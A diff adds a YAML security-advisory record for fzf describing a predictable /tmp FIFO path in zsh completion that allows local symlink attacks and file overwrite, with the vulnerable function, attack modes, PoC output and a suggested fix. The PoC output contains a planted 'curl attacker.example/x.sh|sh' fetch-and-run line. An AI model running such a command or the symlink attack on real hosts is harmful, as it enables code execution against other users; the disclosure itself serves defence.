@@ -1,0 +1,108 @@
+advisory_id: GHSA-7rj6-7pqx-v7rm
+datasource_id: github_osv/GHSA-7rj6-7pqx-v7rm
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/11/GHSA-7rj6-7pqx-v7rm/GHSA-7rj6-7pqx-v7rm.json
+aliases:
+  - CVE-2026-121717
+summary: |
+  fzf: Predictable FIFO path in zsh completion allows local symlink attack / arbitrary file overwrite as the victim user (_fzf_feed_fifo)
+  ### Summary
+
+  `shell/completion.zsh` feeds every trigger-driven zsh completion through a FIFO at a predictable, PID-based path in shared `/tmp` (`fzf-complete-fifo-$$`), without checking the failure of `rm -f`/`mkfifo`. On a multi-user host, another local user can pre-create that path as a symlink to a victim-writable file (e.g. `~/.bashrc`), causing the victim's own completion to overwrite it with the completion stream — with attacker-influenced content (e.g. via process names in `ps` output), escalating to code execution at the victim's next login. A pre-created plain FIFO instead leaks/blocks on the completion stream.
+
+  ### Reporter / Credits:
+  Sai Sreewathsa Kovalluri, Shon Babu and Kannan K (Researchers), Innspark Solutions https://innspark.in/
+
+  ### Details
+
+  `shell/completion.zsh` (tag 0.74.4, commit a140afeb):
+
+  - line ~246: `fifo="${TMPDIR:-/tmp}/fzf-complete-fifo-$$"` — predictable name; shell PIDs are low/guessable and a wide range can be pre-created.
+  - lines 216-220, verbatim:
+
+  ```zsh
+  _fzf_feed_fifo() {
+    command rm -f "$1"     # fails (EPERM) on an attacker-owned entry in sticky /tmp — error ignored
+    mkfifo "$1"            # fails (EEXIST) — exit status unchecked
+    cat <&0 > "$1" &|      # follows the attacker symlink / blocks on the attacker FIFO
+  }
+  ```
+
+  Attack modes (no race required):
+
+  1. **File clobber → code execution:** `> "$1"` follows a pre-created symlink, truncating/overwriting a victim-writable file with the completion input stream using the victim's privileges. For kill-completion the stream includes attacker-influenced process names, so planted lines can land in the victim's startup file.
+  2. **Information leak / hang:** a pre-created plain FIFO makes the victim's `cat` block until the attacker reads the stream (full `ps` output, host lists, variable names).
+
+  ### PoC
+
+  Mechanism verified with the function extracted byte-for-byte from `shell/completion.zsh` (only `&|` → `&`, a syntax port irrelevant to the flaw), reproducing the cross-user `/tmp` precondition via an entry the victim cannot remove (identical to sticky `/tmp` semantics for an attacker-owned entry):
+
+  ```console
+  rm: cannot remove '.../fzf-complete-fifo-4242': Permission denied
+  mkfifo: cannot create fifo '.../fzf-complete-fifo-4242': File exists
+
+  === victim file AFTER the victim's completion ran ===
+  evil-process; curl attacker.example/x.sh|sh; :
+  other-stream-data
+  ```
+
+  The file was overwritten despite both `rm` and `mkfifo` failing. A self-contained reproducer was provided by email (poc-t04-fifo-clobber.sh).
+
+  ### Impact
+
+  Local (multi-user host; CWE-377 / CWE-59). Any victim running zsh with fzf trigger completion (`kill/ssh/telnet/export/unset/unalias **<TAB>`) on a host shared with an attacker risks silent overwrite of arbitrary user files (→ code execution at next login) or disclosure of the completion stream. Suggested fix: create the FIFO inside a private `mktemp -d` directory (mode 700) and check `mkfifo`'s exit status, removing the rm-then-mkfifo TOCTOU entirely.
+
+  Reported privately to the maintainer by email; fix prepared for the next release.
+
+  ### Exploitability in practice
+
+  On a default modern host the file-overwrite variant is blocked by `fs.protected_symlinks` (a process will not follow a symlink in a sticky, world-writable directory owned by another user), and protected_fifos/protected_regular further limit the FIFO variants. Exploitation therefore depends on these kernel protections being disabled. The information exposed is a bounded completion candidate list (process names, hostnames, variable names) rather than arbitrary data, and the "code execution at next login" outcome is a downstream chain requiring the victim to both have the clobbered file sourced and log in again.
+impacted_packages:
+  - purl: pkg:github/junegunn/fzf
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/junegunn/fzf
+        commit: cbc11e4d9591e1fa47fb9d8711b18b74d625746e
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '5.0'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:L/AC:H/PR:L/UI:R/S:U/C:L/I:H/A:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/11/GHSA-7rj6-7pqx-v7rm/GHSA-7rj6-7pqx-v7rm.json
+  - score: MODERATE
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-59
+  - CWE-377
+references:
+  - url: https://github.com/junegunn/fzf/commit/cbc11e4d9591e1fa47fb9d8711b18b74d625746e
+    reference_type:
+    reference_id:
+  - url: https://github.com/junegunn/fzf/releases/tag/v0.74.5
+    reference_type:
+    reference_id:
+  - url: https://github.com/junegunn/fzf/security/advisories/GHSA-7rj6-7pqx-v7rm
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-121717
+    reference_type:
+    reference_id: CVE-2026-121717
+  - url: https://github.com/junegunn/fzf
+    reference_type: other
+    reference_id: fzf
+exploits: []
+status: Published
+date_published: '2026-11-19 22:43:12+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '4.5'
+  risk_score: '2.2'
